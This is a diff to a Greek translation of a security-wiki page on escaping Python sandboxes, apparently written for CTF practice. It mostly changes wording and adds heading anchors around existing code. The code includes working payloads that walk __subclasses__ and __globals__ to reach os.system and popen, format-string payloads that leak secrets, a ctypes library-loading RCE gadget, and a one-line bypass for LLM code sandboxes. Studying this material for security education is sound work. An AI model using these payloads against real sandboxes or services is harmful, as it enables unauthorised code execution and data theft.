+Ωστόσο, **από προεπιλογή, η Python εισάγει πολλές λειτουργικές μονάδες στη μνήμη**. Αυτές οι λειτουργικές μονάδες μπορεί να φαίνονται ακίνδυνες, αλλά ορισμένες από αυτές **εισάγουν επίσης επικίνδυνες** λειτουργίες, οι οποίες μπορούν να αξιοποιηθούν για να επιτευχθεί ακόμη και **αυθαίρετη εκτέλεση κώδικα**.<sup>[[4]](#references)[[5]](#references)</sup>
 
-Στα παρακάτω παραδείγματα μπορείτε να δείτε πώς να **εκμεταλλευτείτε** κάποια από αυτά τα «**αβλαβή**» modules που έχουν φορτωθεί, για να **αποκτήσετε πρόσβαση** σε **επικίνδυνες** **λειτουργίες** στο εσωτερικό τους.
+Στα παρακάτω παραδείγματα μπορείτε να δείτε πώς να **εκμεταλλευτείτε** ορισμένες από αυτές τις «**ακίνδυνες**» λειτουργικές μονάδες που έχουν φορτωθεί, για να **αποκτήσετε πρόσβαση** σε **επικίνδυνες** **λειτουργίες** τους.
 
 **Python2**
 
@@ -499,7 +499,7 @@ get_flag.__globals__['__builtins__']
 
 [**Παρακάτω υπάρχει μια μεγαλύτερη συνάρτηση**](#recursive-search-of-builtins-globals) για να βρείτε δεκάδες/**εκατοντάδες** **σημεία** όπου μπορείτε να βρείτε τα **builtins**.
 
-#### Python2 και Python3
+#### <span class="translation-source-anchor" id="python2-and-python3"></span>Python2 και Python3
 
 ```python
 # Recover __builtins__ and make everything easier
@@ -507,7 +507,7 @@ __builtins__= [x for x in (1).__class__.__base__.__subclasses__() if x.__name__ 
 __builtins__["__import__"]('os').system('ls')
 ```
 
-### Builtins payloads
+### <span class="translation-source-anchor" id="builtins-payloads"></span>Φορτία εκμετάλλευσης Builtins
 
 ```python
 # Possible payloads once you have found the builtins
@@ -517,9 +517,9 @@ __builtins__["__import__"]("os").system("ls")
 # See them below
 ```
 
-## Καθολικές και τοπικές μεταβλητές
+## <span class="translation-source-anchor" id="globals-and-locals"></span>Καθολικές και τοπικές μεταβλητές
 
-Ο έλεγχος των **`globals`** και **`locals`** είναι ένας καλός τρόπος να μάθετε τι μπορείτε να προσπελάσετε.
+Ο έλεγχος των **`globals`** και **`locals`** είναι ένας καλός τρόπος για να μάθετε σε τι μπορείτε να αποκτήσετε πρόσβαση.
 
 ```python
 >>> globals()
@@ -547,13 +547,13 @@ class_obj.__init__.__globals__
 
 [**Παρακάτω υπάρχει μια μεγαλύτερη συνάρτηση**](#recursive-search-of-builtins-globals) για να βρείτε δεκάδες/**εκατοντάδες** **σημεία** όπου μπορείτε να βρείτε τα **globals**.
 
-## Ανακάλυψη αυθαίρετης εκτέλεσης
+## <span class="translation-source-anchor" id="discover-arbitrary-execution"></span>Εντοπισμός αυθαίρετης εκτέλεσης
 
-Εδώ θέλω να εξηγήσω πώς μπορείτε να ανακαλύψετε εύκολα **περισσότερες επικίνδυνες φορτωμένες λειτουργίες** και να προτείνετε πιο αξιόπιστα exploits.
+Εδώ θέλω να εξηγήσω πώς μπορείτε να εντοπίζετε εύκολα **περισσότερες επικίνδυνες φορτωμένες λειτουργίες** και να προτείνω πιο αξιόπιστες μεθόδους εκμετάλλευσης.
 
-#### Πρόσβαση σε subclasses με παρακάμψεις
+#### <span class="translation-source-anchor" id="accessing-subclasses-with-bypasses"></span>Πρόσβαση σε υποκλάσεις με παρακάμψεις
 
-Ένα από τα πιο ευαίσθητα μέρη αυτής της τεχνικής είναι η δυνατότητα **πρόσβασης στις βασικές subclasses**. Στα προηγούμενα παραδείγματα αυτό γινόταν με τη χρήση του `''.__class__.__base__.__subclasses__()`, αλλά υπάρχουν **και άλλοι πιθανοί τρόποι**:
+Ένα από τα πιο ευαίσθητα σημεία αυτής της τεχνικής είναι η δυνατότητα **πρόσβασης στις βασικές υποκλάσεις**. Στα προηγούμενα παραδείγματα αυτό γινόταν με τη χρήση του `''.__class__.__base__.__subclasses__()`, αλλά υπάρχουν **και άλλοι πιθανοί τρόποι**:
 
 ```python
 #You can access the base from mostly anywhere (in regular conditions)
@@ -583,22 +583,22 @@ defined_func.__class__.__base__.__subclasses__()
 (''|attr('\x5f\x5fclass\x5f\x5f')|attr('\x5f\x5fmro\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')(1)|attr('\x5f\x5fsubclasses\x5f\x5f')()|attr('\x5f\x5fgetitem\x5f\x5f')(132)|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('popen'))('cat+flag.txt').read()
 ```
 
-### Εύρεση φορτωμένων επικίνδυνων βιβλιοθηκών
+### <span class="translation-source-anchor" id="finding-dangerous-libraries-loaded"></span>Εύρεση επικίνδυνων φορτωμένων βιβλιοθηκών
 
-Για παράδειγμα, γνωρίζοντας ότι με τη βιβλιοθήκη **`sys`** είναι δυνατό να γίνει **import αυθαίρετων βιβλιοθηκών**, μπορείτε να αναζητήσετε όλα τα **φορτωμένα modules που έχουν κάνει import το `sys`** μέσα τους:
+Για παράδειγμα, γνωρίζοντας ότι με τη βιβλιοθήκη **`sys`** είναι δυνατή η **εισαγωγή αυθαίρετων βιβλιοθηκών**, μπορείτε να αναζητήσετε όλες τις **φορτωμένες λειτουργικές μονάδες που έχουν εισαγάγει τη sys**:
 
 ```python
 [ x.__name__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ]
 ['_ModuleLock', '_DummyModuleLock', '_ModuleLockManager', 'ModuleSpec', 'FileLoader', '_NamespacePath', '_NamespaceLoader', 'FileFinder', 'zipimporter', '_ZipImportResourceReader', 'IncrementalEncoder', 'IncrementalDecoder', 'StreamReaderWriter', 'StreamRecoder', '_wrap_close', 'Quitter', '_Printer', 'WarningMessage', 'catch_warnings', '_GeneratorContextManagerBase', '_BaseExitStack', 'Untokenizer', 'FrameSummary', 'TracebackException', 'CompletedProcess', 'Popen', 'finalize', 'NullImporter', '_HackedGetData', '_localized_month', '_localized_day', 'Calendar', 'different_locale', 'SSLObject', 'Request', 'OpenerDirector', 'HTTPPasswordMgr', 'AbstractBasicAuthHandler', 'AbstractDigestAuthHandler', 'URLopener', '_PaddedFile', 'CompressedValue', 'LogRecord', 'PercentStyle', 'Formatter', 'BufferingFormatter', 'Filter', 'Filterer', 'PlaceHolder', 'Manager', 'LoggerAdapter', '_LazyDescr', '_SixMetaPathImporter', 'MimeTypes', 'ConnectionPool', '_LazyDescr', '_SixMetaPathImporter', 'Bytecode', 'BlockFinder', 'Parameter', 'BoundArguments', 'Signature', '_DeprecatedValue', '_ModuleWithDeprecations', 'Scrypt', 'WrappedSocket', 'PyOpenSSLContext', 'ZipInfo', 'LZMACompressor', 'LZMADecompressor', '_SharedFile', '_Tellable', 'ZipFile', 'Path', '_Flavour', '_Selector', 'JSONDecoder', 'Response', 'monkeypatch', 'InstallProgress', 'TextProgress', 'BaseDependency', 'Origin', 'Version', 'Package', '_Framer', '_Unframer', '_Pickler', '_Unpickler', 'NullTranslations']
 ```
 
-Υπάρχουν πολλά, και **χρειαζόμαστε μόνο ένα** για να εκτελέσουμε εντολές:
+Υπάρχουν πολλές, και **χρειαζόμαστε μόνο μία** για να εκτελέσουμε εντολές:
 
 ```python
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ][0]["sys"].modules["os"].system("ls")
 ```
 
-Μπορούμε να κάνουμε το ίδιο με **άλλες βιβλιοθήκες** που γνωρίζουμε ότι μπορούν να χρησιμοποιηθούν για **εκτέλεση εντολών**:
+Μπορούμε να κάνουμε το ίδιο και με **άλλες βιβλιοθήκες** που γνωρίζουμε ότι μπορούν να χρησιμοποιηθούν για την **εκτέλεση εντολών**:
 
 ```python
 #os
@@ -634,7 +634,7 @@ defined_func.__class__.__base__.__subclasses__()
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "pdb" in x.__init__.__globals__ ][0]["pdb"].os.system("ls")
 ```
 
-Επιπλέον, θα μπορούσαμε ακόμη και να αναζητήσουμε ποια modules φορτώνουν κακόβουλες βιβλιοθήκες:
+Επιπλέον, θα μπορούσαμε ακόμη και να αναζητήσουμε ποιες λειτουργικές μονάδες φορτώνουν κακόβουλες βιβλιοθήκες:
 
 ```python
 bad_libraries_names = ["os", "commands", "subprocess", "pty", "importlib", "imp", "sys", "builtins", "pip", "pdb"]
@@ -655,7 +655,7 @@ pdb:
 """
 ```
 
-Επιπλέον, αν πιστεύετε ότι **άλλες βιβλιοθήκες** μπορεί να είναι σε θέση να **καλούν συναρτήσεις για την εκτέλεση εντολών**, μπορούμε επίσης να **φιλτράρουμε με βάση τα ονόματα των συναρτήσεων** στις πιθανές βιβλιοθήκες:
+Επιπλέον, αν πιστεύετε ότι **άλλες βιβλιοθήκες** ενδέχεται να μπορούν να **καλούν συναρτήσεις για την εκτέλεση εντολών**, μπορούμε επίσης να **φιλτράρουμε με βάση τα ονόματα των συναρτήσεων** στις πιθανές βιβλιοθήκες:
 
 ```python
 bad_libraries_names = ["os", "commands", "subprocess", "pty", "importlib", "imp", "sys", "builtins", "pip", "pdb"]
@@ -690,10 +690,10 @@ __builtins__: _ModuleLock, _DummyModuleLock, _ModuleLockManager, ModuleSpec, Fil
 """
 ```
 
-## Αναδρομική αναζήτηση των Builtins, Globals...
+## <span class="translation-source-anchor" id="recursive-search-of-builtins-globals"></span>Αναδρομική αναζήτηση ενσωματωμένων στοιχείων, καθολικών μεταβλητών...
 
 > [!WARNING]
-> Αυτό είναι απλώς **φοβερό**. Αν **ψάχνετε για ένα object όπως τα globals, builtins, open ή οτιδήποτε άλλο**, απλώς χρησιμοποιήστε αυτό το script για να **εντοπίσετε αναδρομικά σημεία όπου μπορείτε να βρείτε αυτό το object.**
+> Αυτό είναι απλώς **φανταστικό**. Αν **ψάχνετε για ένα αντικείμενο όπως τα globals, builtins, open ή οτιδήποτε άλλο** , χρησιμοποιήστε απλώς αυτό το σκριπτ για να **εντοπίσετε αναδρομικά τα σημεία όπου μπορείτε να βρείτε αυτό το αντικείμενο.**
 
 ```python
 import os, sys # Import these to find more gadgets
@@ -811,16 +811,16 @@ if __name__ == "__main__":
     main()
 ```
 
-Μπορείτε να ελέγξετε το αποτέλεσμα αυτού του script σε αυτή τη σελίδα:
+Μπορείτε να δείτε το αποτέλεσμα αυτού του σκριπτ σε αυτήν τη σελίδα:
 
 
 {{#ref}}
 https://github.com/carlospolop/hacktricks/blob/master/generic-methodologies-and-resources/python/bypass-python-sandboxes/broken-reference/README.md
 {{#endref}}
 
-## Python Format String
+## <span class="translation-source-anchor" id="python-format-string"></span>Συμβολοσειρά μορφοποίησης Python
 
-Αν **στείλετε** μια **συμβολοσειρά** στην Python που πρόκειται να **μορφοποιηθεί**, μπορείτε να χρησιμοποιήσετε `{}` για να αποκτήσετε πρόσβαση σε **εσωτερικές πληροφορίες της Python.** Για παράδειγμα, μπορείτε να χρησιμοποιήσετε τα προηγούμενα παραδείγματα για να αποκτήσετε πρόσβαση στα globals ή στα builtins.<sup>[[14]](#references)</sup>
+Αν **στείλετε** στην Python μια **συμβολοσειρά** που πρόκειται να **μορφοποιηθεί**, μπορείτε να χρησιμοποιήσετε το `{}` για να αποκτήσετε πρόσβαση σε **εσωτερικές πληροφορίες της Python.** Για παράδειγμα, μπορείτε να χρησιμοποιήσετε τα προηγούμενα παραδείγματα για να αποκτήσετε πρόσβαση στα globals ή στα builtins.<sup>[[14]](#references)</sup>
 
 ```python
 # Example from https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/
@@ -842,18 +842,18 @@ st = "{people_obj.__init__.__globals__[CONFIG][KEY]}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-Σημειώστε πώς μπορείτε να **προσπελάσετε attributes** με κανονικό τρόπο, χρησιμοποιώντας **τελεία**, όπως `people_obj.__init__`, και ένα **στοιχείο dict** με **αγκύλες** χωρίς εισαγωγικά: `__globals__[CONFIG]`
+Σημειώστε ότι μπορείτε να **αποκτήσετε πρόσβαση σε γνωρίσματα** με τον συνηθισμένο τρόπο, με μια **τελεία** , όπως στο `people_obj.__init__`, και σε **στοιχεία λεξικού** με **παρενθέσεις** , χωρίς εισαγωγικά: `__globals__[CONFIG]`
 
-Σημειώστε επίσης ότι μπορείτε να χρησιμοποιήσετε το `.__dict__` για να απαριθμήσετε τα στοιχεία ενός αντικειμένου: `get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)`
+Σημειώστε επίσης ότι μπορείτε να χρησιμοποιήσετε το `.__dict__` για να απαριθμήσετε τα στοιχεία ενός αντικειμένου `get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)`
 
-Ένα ακόμη ενδιαφέρον χαρακτηριστικό των format strings είναι η δυνατότητα **εκτέλεσης** των **συναρτήσεων** **`str`**, **`repr`** και **`ascii`** στο συγκεκριμένο αντικείμενο, προσθέτοντας αντίστοιχα **`!s`**, **`!r`**, **`!a`**:
+Ένα άλλο ενδιαφέρον χαρακτηριστικό των συμβολοσειρών μορφοποίησης είναι η δυνατότητα **εκτέλεσης** των **συναρτήσεων** **`str`**, **`repr`** και **`ascii`** στο υποδεικνυόμενο αντικείμενο, προσθέτοντας αντίστοιχα **`!s`**, **`!r`**, **`!a`** :
 
 ```python
 st = "{people_obj.__init__.__globals__[CONFIG][KEY]!a}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-Επιπλέον, είναι δυνατό να **γράψετε νέους formatters** σε κλάσεις:
+Επιπλέον, είναι δυνατό να **ορίσετε νέους μορφοποιητές** σε κλάσεις:
 
 ```python
 class HAL9000(object):
@@ -866,17 +866,17 @@ class HAL9000(object):
 #I'm afraid I can't do that.
 ```
 
-**Περισσότερα παραδείγματα** σχετικά με το **format string** μπορείτε να βρείτε στο [**https://pyformat.info/**](https://pyformat.info)
+**Περισσότερα** παραδείγματα **συμβολοσειρών** **μορφοποίησης** μπορείτε να βρείτε στο [**https://pyformat.info/**](https://pyformat.info)
 
 > [!CAUTION]
-> Δείτε επίσης την ακόλουθη σελίδα για gadgets που θα δ**ιαβάζουν ευαίσθητες πληροφορίες από εσωτερικά αντικείμενα της Python**:
+> Δείτε επίσης την ακόλουθη σελίδα για gadgets που θα **διαβάσουν ευαίσθητες πληροφορίες από εσωτερικά αντικείμενα της Python**:
 
 
 {{#ref}}
 ../python-internal-read-gadgets.md
 {{#endref}}
 
-### Payloads για αποκάλυψη ευαίσθητων πληροφοριών
+### <span class="translation-source-anchor" id="sensitive-information-disclosure-payloads"></span>Ωφέλιμα φορτία αποκάλυψης ευαίσθητων πληροφοριών
 
 ```python
 {whoami.__class__.__dict__}
@@ -894,22 +894,22 @@ x = new_user.User(username='{i.find.__globals__[so].mapperlib.sys.modules[__main
 str(x) # Out: clueless
 ```
 
-### Παράκαμψη LLM Jails
+### <span class="translation-source-anchor" id="llm-jails-bypass"></span>Παράκαμψη των LLM Jails
 
 Από [εδώ](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce): `().class.base.subclasses()[108].load_module('os').system('dir')`.<sup>[[12]](#references)</sup>
 
-### Από format σε RCE με φόρτωση libraries
+### <span class="translation-source-anchor" id="from-format-to-rce-loading-libraries"></span>Από τη μορφοποίηση στην RCE με φόρτωση βιβλιοθηκών
 
-Σύμφωνα με το [**TypeMonkey chall από αυτό το writeup**](https://corgi.rip/posts/buckeye-writeups/), είναι δυνατή η φόρτωση αυθαίρετων libraries από τον δίσκο, εκμεταλλευόμενοι το format string vulnerability στην python.<sup>[[13]](#references)</sup>
+Σύμφωνα με το [**TypeMonkey chall από αυτήν την ανάρτηση**](https://corgi.rip/posts/buckeye-writeups/), είναι δυνατό να φορτωθούν αυθαίρετες βιβλιοθήκες από τον δίσκο, κάνοντας κατάχρηση της ευπάθειας συμβολοσειράς μορφοποίησης στην Python.<sup>[[13]](#references)</sup>
 
-Υπενθυμίζουμε ότι κάθε φορά που εκτελείται μια ενέργεια στην python, εκτελείται κάποια function. Για παράδειγμα, το `2*3` θα εκτελέσει **`(2).mul(3)`**, ενώ το **`{'a':'b'}.__getitem__('a')`** θα εκτελεστεί για το `{'a':'b'}['a']`.
+Ως υπενθύμιση, κάθε φορά που εκτελείται μια ενέργεια στην Python, εκτελείται κάποια συνάρτηση. Για παράδειγμα, το `2*3` θα εκτελέσει το **`(2).mul(3)`** ή το **`{'a':'b'}['a']`** θα εκτελεστεί ως **`{'a':'b'}.__getitem__('a')`**.
 
-Υπάρχουν κι άλλα παρόμοια παραδείγματα στην ενότητα [**Εκτέλεση Python χωρίς κλήσεις**](#python-execution-without-calls).
+Υπάρχουν περισσότερα τέτοια παραδείγματα στην ενότητα [**Εκτέλεση Python χωρίς κλήσεις**](#python-execution-without-calls).
 
-Ένα python format string vuln δεν επιτρέπει την εκτέλεση function (δεν επιτρέπει τη χρήση παρενθέσεων), οπότε δεν είναι δυνατή η επίτευξη RCE όπως με το `'{0.system("/bin/sh")}'.format(os)`.\
-Ωστόσο, είναι δυνατή η χρήση του `[]`. Επομένως, αν κάποια κοινή python library έχει μια μέθοδο **`__getitem__`** ή **`__getattr__`** που εκτελεί αυθαίρετο κώδικα, είναι δυνατή η εκμετάλλευσή τους για την επίτευξη RCE.
+Μια ευπάθεια συμβολοσειράς μορφοποίησης στην Python δεν επιτρέπει την εκτέλεση συναρτήσεων (δεν επιτρέπει τη χρήση παρενθέσεων), επομένως δεν είναι δυνατό να επιτευχθεί RCE όπως στο `'{0.system("/bin/sh")}'.format(os)`.\
+Ωστόσο, είναι δυνατό να χρησιμοποιηθεί το `[]`. Επομένως, αν μια συνηθισμένη βιβλιοθήκη Python διαθέτει μέθοδο **`__getitem__`** ή **`__getattr__`** που εκτελεί αυθαίρετο κώδικα, είναι δυνατό να γίνει κατάχρηση αυτών των μεθόδων για την επίτευξη RCE.
 
-Αναζητώντας ένα τέτοιο gadget στην python, το writeup προτείνει αυτό το [**Github search query**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code). Εκεί βρήκε [αυτό](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463):
+Αναζητώντας στην Python ένα τέτοιο gadget, η ανάρτηση προτείνει αυτό το [**ερώτημα αναζήτησης στο GitHub**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code). Εκεί βρήκε αυτό το [ένα](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463):
 
 ```python
 class LibraryLoader(object):
@@ -933,22 +933,22 @@ cdll = LibraryLoader(CDLL)
 pydll = LibraryLoader(PyDLL)
 ```
 
-Αυτό το gadget επιτρέπει τη **φόρτωση μιας βιβλιοθήκης από τον δίσκο**. Επομένως, χρειάζεται με κάποιον τρόπο να **εγγραφεί ή να μεταφορτωθεί η βιβλιοθήκη που θα φορτωθεί**, σωστά μεταγλωττισμένη, στον διακομιστή-στόχο.
+Αυτό το εργαλείο επιτρέπει τη **φόρτωση μιας βιβλιοθήκης από τον δίσκο**. Επομένως, χρειάζεται με κάποιον τρόπο να **γράψουμε ή να ανεβάσουμε τη βιβλιοθήκη που θα φορτωθεί** στον διακομιστή-στόχο, σωστά μεταγλωττισμένη.
 
 ```python
 '{i.find.__globals__[so].mapperlib.sys.modules[ctypes].cdll[/path/to/file]}'
 ```
 
-Η πρόκληση στην πραγματικότητα εκμεταλλεύεται μια άλλη ευπάθεια στον διακομιστή, η οποία επιτρέπει τη δημιουργία αυθαίρετων αρχείων στον δίσκο του διακομιστή.
+Η πρόκληση εκμεταλλεύεται στην πραγματικότητα μια άλλη ευπάθεια του διακομιστή, η οποία επιτρέπει τη δημιουργία αυθαίρετων αρχείων στον δίσκο του διακομιστή.
 
-## Ανάλυση αντικειμένων Python
+## <span class="translation-source-anchor" id="dissecting-python-objects"></span>Ανάλυση αντικειμένων Python
 
 > [!TIP]
-> Αν θέλετε να **μάθετε** σε βάθος για το **python bytecode**, διαβάστε αυτήν την **εξαιρετική** ανάρτηση σχετικά με το θέμα: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
+> Αν θέλετε να **μάθετε** σε βάθος για τον **bytecode της Python** , διαβάστε αυτήν την **εξαιρετική** ανάρτηση σχετικά με το θέμα: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
 
-Σε ορισμένα CTFs μπορεί να σας δοθεί το όνομα μιας **custom function όπου βρίσκεται το flag** και να χρειάζεται να δείτε τα **εσωτερικά** της **function** για να το εξαγάγετε.
+Σε ορισμένα CTF μπορεί να σας δοθεί το όνομα μιας **προσαρμοσμένης συνάρτησης όπου βρίσκεται η σημαία** και να χρειαστεί να εξετάσετε τα **εσωτερικά** της **συνάρτησης** για να την εξαγάγετε.
 
-Αυτή είναι η function που πρέπει να επιθεωρήσετε:
+Αυτή είναι η συνάρτηση που πρέπει να εξετάσετε:
 
 ```python
 def get_flag(some_input):
@@ -961,7 +961,7 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-#### dir
+#### <span class="translation-source-anchor" id="dir"></span>κατάλογος
 
 ```python
 dir() #General dir() to find what we have loaded
@@ -970,9 +970,9 @@ dir(get_flag) #Get info tof the function
 ['__call__', '__class__', '__closure__', '__code__', '__defaults__', '__delattr__', '__dict__', '__doc__', '__format__', '__get__', '__getattribute__', '__globals__', '__hash__', '__init__', '__module__', '__name__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'func_closure', 'func_code', 'func_defaults', 'func_dict', 'func_doc', 'func_globals', 'func_name']
 ```
 
-#### globals
+#### <span class="translation-source-anchor" id="globals"></span>καθολικές μεταβλητές
 
-Τα `__globals__` και `func_globals` (ίδια) παρέχουν πρόσβαση στο global περιβάλλον. Στο παράδειγμα μπορείτε να δείτε ορισμένα imported modules, κάποιες global μεταβλητές και τις τιμές τους:
+`__globals__` και `func_globals` (ίδια λειτουργία): Λαμβάνει το καθολικό περιβάλλον. Στο παράδειγμα μπορείτε να δείτε ορισμένες εισαγόμενες ενότητες, μερικές καθολικές μεταβλητές και τις τιμές τους:
 
 ```python
 get_flag.func_globals
@@ -983,11 +983,11 @@ get_flag.__globals__
 CustomClassObject.__class__.__init__.__globals__
 ```
 
-[**Δείτε εδώ περισσότερα σημεία για να αποκτήσετε globals**](#globals-and-locals)
+[**Δείτε εδώ περισσότερους τρόπους λήψης καθολικών μεταβλητών**](#globals-and-locals)
 
-### **Πρόσβαση στον κώδικα της συνάρτησης**
+### <span class="translation-source-anchor" id="accessing-the-function-code"></span>**Πρόσβαση στον κώδικα της συνάρτησης**
 
-**`__code__`** και `func_code`: Μπορείτε να **προσπελάσετε** αυτό το **χαρακτηριστικό** της συνάρτησης για να **αποκτήσετε το αντικείμενο κώδικα** της συνάρτησης.
+**`__code__`** και `func_code`: Μπορείτε να **προσπελάσετε** αυτό το **χαρακτηριστικό** της συνάρτησης για να **λάβετε το αντικείμενο κώδικα** της.
 
 ```python
 # In our current example
@@ -1003,7 +1003,7 @@ dir(get_flag.__code__)
 ['__class__', '__cmp__', '__delattr__', '__doc__', '__eq__', '__format__', '__ge__', '__getattribute__', '__gt__', '__hash__', '__init__', '__le__', '__lt__', '__ne__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'co_argcount', 'co_cellvars', 'co_code', 'co_consts', 'co_filename', 'co_firstlineno', 'co_flags', 'co_freevars', 'co_lnotab', 'co_name', 'co_names', 'co_nlocals', 'co_stacksize', 'co_varnames']
 ```
 
-### Λήψη πληροφοριών κώδικα
+### <span class="translation-source-anchor" id="getting-code-information"></span>Λήψη πληροφοριών κώδικα
 
 ```python
 # Another example
@@ -1051,7 +1051,7 @@ get_flag.__code__.co_code
 'd\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S'
 ```
 
-### **Αποσυναρμολόγηση μιας συνάρτησης**
+### <span class="translation-source-anchor" id="disassembly-a-function"></span>**Αποσυναρμολόγηση μιας συνάρτησης**
 
 ```python
 import dis
@@ -1081,7 +1081,7 @@ dis.dis(get_flag)
              47 RETURN_VALUE
 ```
 
-Παρατηρήστε ότι **αν δεν μπορείτε να κάνετε import το `dis` στο python sandbox**, μπορείτε να αποκτήσετε το **bytecode** της συνάρτησης (`get_flag.func_code.co_code`) και να το **disassemble** τοπικά. Δεν θα δείτε το περιεχόμενο των μεταβλητών που φορτώνονται (`LOAD_CONST`), αλλά μπορείτε να τις μαντέψετε από το (`get_flag.func_code.co_consts`), επειδή το `LOAD_CONST` δείχνει επίσης το offset της μεταβλητής που φορτώνεται.
+Σημειώστε ότι **αν δεν μπορείτε να εισαγάγετε το `dis` στο sandbox της Python** , μπορείτε να λάβετε τον **bytecode** της συνάρτησης (`get_flag.func_code.co_code`) και να τον **αποσυναρμολογήσετε** τοπικά. Δεν θα δείτε τις τιμές των μεταβλητών που φορτώνονται (`LOAD_CONST`), αλλά μπορείτε να τις συμπεράνετε από το (`get_flag.func_code.co_consts`), επειδή το `LOAD_CONST` δείχνει επίσης τη μετατόπιση της μεταβλητής που φορτώνεται.
 
 ```python
 dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S')
@@ -1105,10 +1105,10 @@ dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x0
          47 RETURN_VALUE
 ```
 
-## Μεταγλώττιση Python
+## <span class="translation-source-anchor" id="compiling-python"></span>Μεταγλώττιση Python
 
-Τώρα, ας φανταστούμε ότι με κάποιον τρόπο μπορείς να **εξαγάγεις τις πληροφορίες για μια συνάρτηση που δεν μπορείς να εκτελέσεις**, αλλά **χρειάζεται** να την **εκτελέσεις**.\
-Όπως στο ακόλουθο παράδειγμα, μπορείς **να αποκτήσεις πρόσβαση στο code object** αυτής της συνάρτησης, αλλά διαβάζοντας απλώς το disassemble **δεν ξέρεις πώς να υπολογίσεις το flag** (_φαντάσου μια πιο σύνθετη συνάρτηση `calc_flag`_).<sup>[[3]](#references)</sup>
+Τώρα, ας υποθέσουμε ότι με κάποιον τρόπο μπορείτε να **εξαγάγετε τις πληροφορίες μιας συνάρτησης που δεν μπορείτε να εκτελέσετε** , αλλά **χρειάζεται** να την **εκτελέσετε** .\
+Όπως στο ακόλουθο παράδειγμα, **μπορείτε να προσπελάσετε το αντικείμενο κώδικα** αυτής της συνάρτησης, αλλά διαβάζοντας μόνο την αποσυναρμολόγηση **δεν γνωρίζετε πώς να υπολογίσετε τη σημαία** (_φανταστείτε μια πιο σύνθετη συνάρτηση `calc_flag`_).<sup>[[3]](#references)</sup>
 
 ```python
 def get_flag(some_input):
@@ -1123,9 +1123,9 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-### Δημιουργία του αντικειμένου code
+### <span class="translation-source-anchor" id="creating-the-code-object"></span>Δημιουργία του αντικειμένου κώδικα
 
-Πρώτα απ’ όλα, πρέπει να γνωρίζουμε **πώς να δημιουργούμε και να εκτελούμε ένα αντικείμενο code**, ώστε να μπορούμε να δημιουργήσουμε ένα για να εκτελέσουμε τη function που έχει γίνει leaked:
+Πρώτα απ’ όλα, πρέπει να μάθουμε **πώς να δημιουργούμε και να εκτελούμε ένα αντικείμενο κώδικα** , ώστε να δημιουργήσουμε ένα για την εκτέλεση της συνάρτησης που διέρρευσε:
 
 ```python
 code_type = type((lambda: None).__code__)
@@ -1147,7 +1147,7 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 ```
 
 > [!TIP]
-> Ανάλογα με την έκδοση της python, οι **parameters** του `code_type` μπορεί να έχουν **διαφορετική σειρά**. Ο καλύτερος τρόπος να διαπιστώσετε τη σειρά των params στην έκδοση της python που χρησιμοποιείτε είναι να εκτελέσετε:
+> Ανάλογα με την έκδοση της Python, οι **παράμετροι** του `code_type` μπορεί να έχουν **διαφορετική σειρά**. Ο καλύτερος τρόπος για να μάθετε τη σειρά των παραμέτρων στην έκδοση Python που χρησιμοποιείτε είναι να εκτελέσετε:
 >
 > ```
 > import types
@@ -1155,10 +1155,10 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 > 'code(argcount, posonlyargcount, kwonlyargcount, nlocals, stacksize,\n      flags, codestring, constants, names, varnames, filename, name,\n      firstlineno, lnotab[, freevars[, cellvars]])\n\nCreate a code object.  Not for the faint of heart.'
 > ```
 
-### Αναδημιουργία μιας leaked function
+### <span class="translation-source-anchor" id="recreating-a-leaked-function"></span>Αναδημιουργία μιας συνάρτησης που διέρρευσε
 
 > [!WARNING]
-> Στο παρακάτω παράδειγμα, θα πάρουμε όλα τα δεδομένα που χρειάζονται για να αναδημιουργήσουμε τη συνάρτηση απευθείας από το code object της. Σε ένα **πραγματικό παράδειγμα**, θα χρειαστεί να κάνετε leak όλες τις **τιμές** που απαιτούνται για την εκτέλεση της συνάρτησης **`code_type`**.
